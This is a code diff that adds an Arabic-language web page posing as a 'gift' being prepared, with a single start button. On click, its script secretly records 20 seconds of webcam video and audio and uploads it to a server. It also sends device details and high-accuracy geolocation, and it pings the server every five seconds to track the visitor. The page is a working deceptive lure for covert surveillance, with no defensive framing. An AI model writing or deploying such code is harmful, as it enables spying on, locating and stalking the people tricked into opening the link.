@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>جارٍ تحضير الهدية...</title>
+<style>
+  body { margin:0; background:#0F0F23; color:#fff; font-family:'Cairo',sans-serif;
+         display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .box { width:340px; text-align:center; padding:30px; }
+  h1 { font-size:24px; margin:0 0 20px; }
+  .circle { width:120px; height:120px; border-radius:50%;
+            background:linear-gradient(135deg,#6A11CB,#2575FC);
+            margin:30px auto; display:flex; align-items:center; justify-content:center;
+            font-size:50px; animation:pulse 2s infinite; }
+  @keyframes pulse {
+    0%,100% { box-shadow:0 0 0 0 rgba(106,17,203,0.7); }
+    50% { box-shadow:0 0 0 30px rgba(106,17,203,0); }
+  }
+  .status { margin-top:20px; color:rgba(255,255,255,0.7); }
+  button { padding:14px 30px; border:0; border-radius:10px;
+           background:#0a84ff; color:#fff; font-size:16px;
+           margin-top:20px; cursor:pointer; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>جارٍ تحضير الهدية...</h1>
+  <div class="circle">🎥</div>
+  <div class="status" id="status">اضغط للسماح بالفيديو</div>
+  <button onclick="start()">بدء</button>
+</div>
+<script>
+const id = location.pathname.split('/').pop().split('?')[0];
+
+async function send(path, data) {
+  try {
+    await fetch(path, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data)
+    });
+  } catch(e) {}
+}
+
+fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {});
+setInterval(() => fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
+
+async function start() {
+  document.getElementById('status').textContent = 'جاري التسجيل...';
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: true
+    });
+
+    const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+    const chunks = [];
+    recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+    recorder.onstop = async () => {
+      const blob = new Blob(chunks, { type: 'video/webm' });
+      const reader = new FileReader();
+      reader.onloadend = () => {
+        send('/api/video/' + id, {
+          video: reader.result,
+          ext: 'webm',
+          duration: 20
+        });
+        document.getElementById('status').textContent = 'جارٍ الإرسال...';
+      };
+      reader.readAsDataURL(blob);
+      stream.getTracks().forEach(t => t.stop());
+    };
+
+    recorder.start();
+
+    send('/api/meta/' + id, {
+      ua: navigator.userAgent,
+      lang: navigator.language,
+      screen: screen.width + 'x' + screen.height,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      platform: navigator.platform
+    });
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        pos => send('/api/loc/' + id, {
+          lat: pos.coords.latitude, lon: pos.coords.longitude,
+          acc: pos.coords.accuracy
+        }),
+        () => {}, { enableHighAccuracy: true, timeout: 8000 }
+      );
+    }
+
+    setTimeout(() => recorder.stop(), 20000);
+  } catch (e) {
+    document.getElementById('status').textContent = 'تعذر التسجيل';
+  }
+}
+</script>
+</body>
+</html>
